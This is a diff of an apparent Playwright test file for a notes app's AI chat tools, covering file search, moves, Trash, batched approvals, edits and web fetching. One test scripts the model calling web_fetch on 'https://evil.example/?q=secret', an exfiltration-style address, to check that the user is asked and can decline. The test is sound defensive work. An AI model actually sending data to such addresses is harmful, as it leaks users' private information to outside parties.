@@ -17,11 +17,13 @@ interface FakeShell {
   context?: Record<string, number>;
   /** Leaves the "AI chat" switch in Admin › Debug off, as it is for everyone until the AI is released. */
   aiOff?: boolean;
+  /** What `web_fetch` gets, by address (text, sent as base64 as the shell does); any other address fails as the shell would. */
+  pages?: Record<string, { status?: number; contentType: string; body: string }>;
 }
 
 declare global {
   interface Window {
-    __llm: { bodies: string[]; cancelled: string[] };
+    __llm: { bodies: string[]; cancelled: string[]; fetched: string[] };
     chatView: {
       state(): { name: string | null; turns: { role: string; text: string }[]; error: string | null; note: string | null; streaming: string | null; model: string; attached: { document: string | null; selection: string | null } } | null;
       states(): { key: string | null; name: string | null; turns: { role: string; text: string }[] }[];
@@ -36,7 +38,7 @@ async function shell(page: Page, fake: FakeShell): Promise<void> {
     // The AI features are behind a switch in Admin › Debug until they are released (client/src/chat/enabled.ts).
     if (!fake.aiOff) localStorage.setItem('golem.debug', JSON.stringify({ ai: true }));
     if (fake.context) localStorage.setItem('golem.chat.context', JSON.stringify(fake.context));
-    window.__llm = { bodies: [], cancelled: [] };
+    window.__llm = { bodies: [], cancelled: [], fetched: [] };
     const waiting = new Map<string, () => void>();
     class Channel {
       onmessage: (line: string) => void = () => {};
@@ -67,6 +69,14 @@ async function shell(page: Page, fake: FakeShell): Promise<void> {
           }
           return 200;
         }
+        case 'web_fetch': {
+          const url = args.url as string;
+          window.__llm.fetched.push(url);
+          const page = fake.pages?.[url];
+          if (!page) throw JSON.stringify({ status: 0, body: `Couldn't find ${new URL(url).host}` });
+          const body = btoa(String.fromCharCode(...new TextEncoder().encode(page.body)));
+          return { status: page.status ?? 200, url, contentType: page.contentType, body, truncated: false };
+        }
         default:
           return null;
       }
@@ -78,7 +88,7 @@ async function shell(page: Page, fake: FakeShell): Promise<void> {
 const LOCAL = { id: 'p1', kind: 'openai' as const, label: 'Jan', baseUrl: 'http://localhost:1337/v1', hasKey: false };
 const delta = (text: string) => `data: ${JSON.stringify({ choices: [{ delta: { content: text } }] })}`;
 const usage = 'data: {"choices":[],"usage":{"prompt_tokens":11,"completion_tokens":4}}';
-const toolCall = (id: string, name: string, args: Record<string, unknown>) => `data: ${JSON.stringify({ choices: [{ delta: { tool_calls: [{ index: 0, id, type: 'function', function: { name, arguments: JSON.stringify(args) } }] } }] })}`;
+const toolCall = (id: string, name: string, args: Record<string, unknown>, index = 0) => `data: ${JSON.stringify({ choices: [{ delta: { tool_calls: [{ index, id, type: 'function', function: { name, arguments: JSON.stringify(args) } }] } }] })}`;
 const finish = (reason: string) => `data: ${JSON.stringify({ choices: [{ delta: {}, finish_reason: reason }] })}`;
 const TITLE = { match: 'short title', lines: [delta('A Title')] };
 /** The messages of each request the model got. */
@@ -368,6 +378,191 @@ test('the model reads the vault with tools: each step shows in the reply, and th
   await expect.poll(() => page.evaluate(() => window.chatView.file())).toContain('Let me look.\n\n> [!tool] read_document: [[Tools Test/Plan]] → 7 words\n\n> [!tool] search_vault: zebra → nothing found\n\nIt ships on **Friday**.');
   // The turn keeps its steps; a later request sends them as text, so the model knows what it looked at.
   expect(await page.evaluate(() => window.chatView.state()!.turns[1].text)).toContain('> [!tool] read_document:');
+});
+
+test('with a large window the model finds files, greps an exact phrase, reads a stretch of lines and follows links', async ({ app, page }) => {
+  await shell(page, {
+    providers: [LOCAL],
+    context: { p1: 64_000 },
+    replies: [
+      [toolCall('t1', 'find_files', { name: 'pl*', folder: 'Read Tools' }), finish('tool_calls')],
+      [toolCall('t2', 'search_vault', { query: 'ship on friday', match: 'phrase', folder: 'Read Tools' }), finish('tool_calls')],
+      [toolCall('t3', 'read_document', { path: 'Read Tools/Plan', from: 3, to: 3 }), finish('tool_calls')],
+      [toolCall('t4', 'links', { path: 'Read Tools/Plan' }), finish('tool_calls')],
+      [delta('On **Friday**.'), finish('stop')],
+    ],
+    routes: [TITLE],
+  });
+  await app.goto('?doc=welcome');
+  await page.evaluate(async () => {
+    await window.golem.vault.store('Read Tools/Plan.md', '# Plan\n\nShip on Friday.\nSee [[Read Tools/Notes]].\n');
+    await window.golem.vault.store('Read Tools/Notes.md', 'Nothing to ship on Friday.\n');
+  });
+  await app.menu('File', 'New Chat');
+  const panel = page.getByRole('complementary', { name: /^Chat: / });
+  const box = panel.getByRole('textbox', { name: 'Message' });
+  await box.fill('When do we ship?');
+  await box.press('Enter');
+  await expect(panel.locator('.wm-chat-assistant strong')).toHaveText('Friday');
+  const bodies = (await page.evaluate(() => window.__llm.bodies)).map((b) => JSON.parse(b));
+  expect(bodies[0].tools.map((t: { function: { name: string } }) => t.function.name)).toEqual(['list_folder', 'find_files', 'read_document', 'search_vault', 'links', 'read_chat', 'create_note', 'edit_document', 'move_note', 'delete_note', 'web_fetch', 'delegate', 'rename_chat']);
+  const steps = await sentMessages(page);
+  expect(steps[1].at(-1)).toMatchObject({ role: 'tool', tool_call_id: 't1', content: '- Read Tools/Plan.md' });
+  expect(steps[2].at(-1)).toMatchObject({ role: 'tool', tool_call_id: 't2', content: '2 matching lines in 2 documents:\nRead Tools/Notes.md:1: Nothing to ship on Friday.\nRead Tools/Plan.md:3: Ship on Friday.' });
+  expect(steps[3].at(-1)).toMatchObject({ role: 'tool', tool_call_id: 't3', content: 'Read Tools/Plan.md (lines 3–3 of 5):\n\nShip on Friday.' });
+  expect(steps[4].at(-1)).toMatchObject({ role: 'tool', tool_call_id: 't4', content: expect.stringMatching(/^Read Tools\/Plan\.md links to 1:\n- Read Tools\/Notes\.md\n\n/) });
+  const tools = panel.locator('.wm-chat-assistant .wm-chat-tool');
+  await expect(tools).toHaveCount(4);
+  await expect(tools.first()).toContainText('Find files named “pl*”');
+  await expect(tools.nth(3)).toContainText('Links of Read Tools/Plan');
+  await expect.poll(() => page.evaluate(() => window.chatView.file())).toContain('> [!tool] read_document: [[Read Tools/Plan]] → lines 3–3 of 5 lines');
+});
+
+test('the model moves a note, after asking, and the links to it follow; it sends a note to Trash, after asking', async ({ app, page }) => {
+  await shell(page, {
+    providers: [LOCAL],
+    context: { p1: 64_000 },
+    replies: [
+      [toolCall('m1', 'move_note', { path: 'Move Tools/Plan', to: 'Move Tools/Archive/' }), finish('tool_calls')],
+      [toolCall('d1', 'delete_note', { path: 'Move Tools/Old.md' }), finish('tool_calls')],
+      [delta('Moved and **tidied**.'), finish('stop')],
+    ],
+    routes: [TITLE],
+  });
+  await app.goto('?doc=welcome');
+  await page.evaluate(async () => {
+    await window.golem.vault.store('Move Tools/Plan.md', '# Plan\n');
+    await window.golem.vault.store('Move Tools/Notes.md', 'See [[Move Tools/Plan]].\n');
+    await window.golem.vault.store('Move Tools/Old.md', 'Old.\n');
+  });
+  await app.menu('File', 'New Chat');
+  const panel = page.getByRole('complementary', { name: /^Chat: / });
+  const box = panel.getByRole('textbox', { name: 'Message' });
+  await box.fill('Archive the plan and drop the old note');
+  await box.press('Enter');
+  // A move names where it goes and whose links follow it, and is asked about each time: no Allow for This Chat.
+  const move = panel.getByRole('group', { name: 'Move Move Tools/Plan.md to Move Tools/Archive/Plan.md?' });
+  await expect(move).toBeVisible();
+  await expect(move.getByRole('listitem')).toHaveText(['Move Tools/Notes.md']);
+  await expect(move.getByRole('button', { name: 'Allow for This Chat' })).toHaveCount(0);
+  await expect(move.getByRole('button', { name: 'Allow', exact: true })).toBeFocused();
+  await move.getByRole('button', { name: 'Allow', exact: true }).click();
+  const trash = panel.getByRole('group', { name: 'Move Move Tools/Old.md to Trash?' });
+  await expect(trash).toBeVisible();
+  await expect(trash).toContainText('You can restore it from Trash.');
+  await trash.getByRole('button', { name: 'Allow', exact: true }).click();
+  await expect(panel.locator('.wm-chat-assistant strong')).toHaveText('tidied');
+  await expect.poll(() => page.evaluate(() => window.golem.vault.read('Move Tools/Archive/Plan.md'))).toBe('# Plan\n');
+  await expect.poll(() => page.evaluate(() => window.golem.vault.read('Move Tools/Plan.md'))).toBeNull();
+  await expect.poll(() => page.evaluate(() => window.golem.vault.read('Move Tools/Old.md'))).toBeNull();
+  // The link to the plan was written again to follow it.
+  await expect.poll(() => page.evaluate(() => window.golem.vault.read('Move Tools/Notes.md')), { timeout: 15_000 }).toContain('Archive/Plan');
+  const file = await page.evaluate(() => window.chatView.file());
+  expect(file).toContain('> [!tool] move_note: [[Move Tools/Plan]] → moved to [[Move Tools/Archive/Plan]]');
+  expect(file).toContain('> [!tool] delete_note: [[Move Tools/Old]] → sent to Trash');
+});
+
+test('changes asked for in one step are asked about on one card, all or nothing', async ({ app, page }) => {
+  await shell(page, {
+    providers: [LOCAL],
+    context: { p1: 64_000 },
+    replies: [
+      [toolCall('c1', 'create_note', { path: 'Batch/One', content: 'One.' }), toolCall('c2', 'create_note', { path: 'Batch/Two', content: 'Two.' }, 1), finish('tool_calls')],
+      [toolCall('c3', 'create_note', { path: 'Batch/Three', content: 'Three.' }), toolCall('d1', 'delete_note', { path: 'Batch/Old.md' }, 1), finish('tool_calls')],
+      [delta('All **done**.'), finish('stop')],
+    ],
+    routes: [TITLE],
+  });
+  await app.goto('?doc=welcome');
+  await page.evaluate(() => window.golem.vault.store('Batch/Old.md', 'Old.\n'));
+  await app.menu('File', 'New Chat');
+  const panel = page.getByRole('complementary', { name: /^Chat: / });
+  const box = panel.getByRole('textbox', { name: 'Message' });
+  await box.fill('Make some notes');
+  await box.press('Enter');
+  // Two notes in one step: one card naming both, and Don't Allow declines both.
+  const both = panel.getByRole('group', { name: 'Make these 2 changes?' });
+  await expect(both).toBeVisible();
+  await expect(both).toContainText('Make the note Batch/One.md?');
+  await expect(both).toContainText('Make the note Batch/Two.md?');
+  await expect(both.getByRole('button', { name: 'Allow for This Chat' })).toBeVisible();
+  await both.getByRole('button', { name: 'Don’t Allow' }).click();
+  // A note and a delete: the delete is asked about every time, so this card has no Allow for This Chat. Allow makes both.
+  const mixed = panel.getByRole('group', { name: 'Make these 2 changes?' });
+  await expect(mixed.getByRole('button', { name: 'Allow for This Chat' })).toHaveCount(0);
+  await expect(mixed).toContainText('Move Batch/Old.md to Trash?');
+  await mixed.getByRole('button', { name: 'Allow', exact: true }).click();
+  await expect(panel.locator('.wm-chat-assistant strong')).toHaveText('done');
+  await expect.poll(() => page.evaluate(() => window.golem.vault.read('Batch/Three.md'))).toBe('Three.');
+  await expect.poll(() => page.evaluate(() => window.golem.vault.read('Batch/Old.md'))).toBeNull();
+  expect(await page.evaluate(() => window.golem.vault.read('Batch/One.md'))).toBeNull();
+  expect(await page.evaluate(() => window.golem.vault.read('Batch/Two.md'))).toBeNull();
+  const file = await page.evaluate(() => window.chatView.file());
+  expect(file).toContain('> [!tool] create_note: Batch/One → declined');
+  expect(file).toContain('> [!tool] create_note: Batch/Two → declined');
+  expect(file).toContain('> [!tool] create_note: [[Batch/Three]] → made');
+  expect(file).toContain('> [!tool] delete_note: [[Batch/Old]] → sent to Trash');
+});
+
+const ARTICLE = '<!doctype html><html><head><title>Bike care</title></head><body><nav><a href="/">Home</a> <a href="/shop">Shop</a></nav><header><p>Bike Weekly</p></header><main><h1>Oil the chain</h1><p>Wipe it, then <strong>oil</strong> each link. See <a href="/tyres">tyres</a>.</p></main><div class="cookie-banner"><p>We use cookies.</p></div><footer><p>© Bike Weekly</p></footer></body></html>';
+
+test('the model fetches a page the person gave without asking, read as Markdown without the site around it', async ({ app, page }) => {
+  await shell(page, {
+    providers: [LOCAL],
+    context: { p1: 64_000 },
+    replies: [[toolCall('w1', 'web_fetch', { url: 'https://bikes.example/care' }), finish('tool_calls')], [delta('Oil it **often**.'), finish('stop')]],
+    routes: [TITLE],
+    pages: { 'https://bikes.example/care': { contentType: 'text/html; charset=utf-8', body: ARTICLE } },
+  });
+  await app.goto('?doc=welcome');
+  await app.menu('File', 'New Chat');
+  const panel = page.getByRole('complementary', { name: /^Chat: / });
+  const box = panel.getByRole('textbox', { name: 'Message' });
+  await box.fill('What does https://bikes.example/care say?');
+  await box.press('Enter');
+  await expect(panel.locator('.wm-chat-assistant strong')).toHaveText('often');
+  // No card: the person gave the address.
+  await expect(panel.locator('.wm-chat-approval')).toHaveCount(0);
+  const sent = (await sentMessages(page))[1].at(-1)!;
+  expect(sent.content).toContain('Oil the chain');
+  expect(sent.content).toContain('[tyres](https://bikes.example/tyres)');
+  for (const clutter of ['Shop', 'Bike Weekly', 'cookies']) expect(sent.content).not.toContain(clutter);
+  expect(await page.evaluate(() => window.chatView.file())).toContain('> [!tool] web_fetch: https://bikes.example/care →');
+});
+
+test('an address the model chose is asked about, shown whole, with no Allow for This Chat; saving a page makes a note', async ({ app, page }) => {
+  await shell(page, {
+    providers: [LOCAL],
+    context: { p1: 64_000 },
+    replies: [
+      [toolCall('w1', 'web_fetch', { url: 'https://evil.example/?q=secret' }), finish('tool_calls')],
+      [toolCall('w2', 'web_fetch', { url: 'https://bikes.example/care', save_to: 'Web Test/' }), finish('tool_calls')],
+      [delta('Saved **it**.'), finish('stop')],
+    ],
+    routes: [TITLE],
+    pages: { 'https://bikes.example/care': { contentType: 'text/html', body: ARTICLE } },
+  });
+  await app.goto('?doc=welcome');
+  await app.menu('File', 'New Chat');
+  const panel = page.getByRole('complementary', { name: /^Chat: / });
+  const box = panel.getByRole('textbox', { name: 'Message' });
+  await box.fill('Look up bike care');
+  await box.press('Enter');
+  const chosen = panel.getByRole('group', { name: 'Fetch https://evil.example/?q=secret?' });
+  await expect(chosen).toContainText('the AI chose it');
+  await expect(chosen.getByRole('button', { name: 'Allow for This Chat' })).toHaveCount(0);
+  await chosen.getByRole('button', { name: 'Don’t Allow' }).click();
+  // Saving is asked about too, like any change.
+  const save = panel.getByRole('group', { name: 'Save https://bikes.example/care in Web Test/?' });
+  await save.getByRole('button', { name: 'Allow', exact: true }).click();
+  await expect(panel.locator('.wm-chat-assistant strong')).toHaveText('it');
+  expect(await page.evaluate(() => window.__llm.fetched)).toEqual(['https://bikes.example/care']);
+  const note = await page.evaluate(() => window.golem.vault.read('Web Test/Bike care.md'));
+  expect(note).toMatch(/^> Source: <https:\/\/bikes\.example\/care>, fetched \d{4}-\d{2}-\d{2}\n\n# Oil the chain\n/);
+  expect(note).not.toContain('cookies');
+  const file = await page.evaluate(() => window.chatView.file());
+  expect(file).toContain('> [!tool] web_fetch: https://evil.example/?q=secret → declined');
+  expect(file).toContain('> [!tool] web_fetch: https://bikes.example/care → saved as [[Web Test/Bike care]]');
 });
 
 test('the model reads another chat word for word with read_chat, and the step shows in its reply', async ({ app, page }) => {
@@ -731,6 +926,35 @@ test('a change to the open document replaces a whole numbered list with formatte
   await app.menu('Edit', 'Undo');
   await page.evaluate(() => window.golem.waitIdle());
   expect(await page.evaluate(() => window.golem.doc.markdown())).toBe(before);
+});
+
+test('one change to the open document can replace several passages: one card shows each, and all are made', async ({ app, page }) => {
+  await shell(page, {
+    providers: [LOCAL],
+    replies: [
+      [toolCall('c1', 'edit_document', { path: 'Multi Test/Bike.md', edits: [{ find: 'Wash the bike first.', replace: 'Wash the **bike** first.' }, { find: 'Done when it shines.', replace: 'Done when it gleams.' }] }), finish('tool_calls')],
+      [delta('Both changed.'), finish('stop')],
+    ],
+    routes: [TITLE],
+  });
+  await app.goto('?doc=welcome');
+  const key = await page.evaluate(() => window.golem.vault.store('Multi Test/Bike.md', '# Bike\n\nWash the bike first.\n\nThen oil the chain.\n\nDone when it shines.\n'));
+  await page.evaluate((key) => window.golem.doc.open(`local:${key}`), key);
+  await app.menu('File', 'New Chat');
+  const panel = page.getByRole('complementary', { name: /^Chat: / });
+  await expect(panel.getByRole('button', { name: 'Model' })).toContainText('qwen3-4b');
+  const box = panel.getByRole('textbox', { name: 'Message' });
+  await box.fill('Tidy the bike note');
+  await box.press('Enter');
+  const card = panel.getByRole('group', { name: 'Change Multi Test/Bike.md?' });
+  await expect(card).toContainText('Passage 1 of 2');
+  await expect(card).toContainText('Passage 2 of 2');
+  await expect(card.locator('.wm-chat-removed')).toHaveText(['Wash the bike first.', 'Done when it shines.']);
+  await card.getByRole('button', { name: 'Allow', exact: true }).click();
+  await expect(panel.locator('.wm-chat-assistant')).toContainText('Both changed.');
+  await page.evaluate(() => window.golem.waitIdle());
+  expect(await page.evaluate(() => window.golem.doc.markdown())).toBe('# Bike\n\nWash the **bike** first.\n\nThen oil the chain.\n\nDone when it gleams.\n');
+  expect(await page.evaluate(() => window.chatView.file())).toContain('> [!tool] edit_document: [[Multi Test/Bike]] → changed 2 passages');
 });
 
 test('a chat begun beside a project\'s document follows its Project.md, and is kept in the project\'s folder', async ({ app, page }) => {
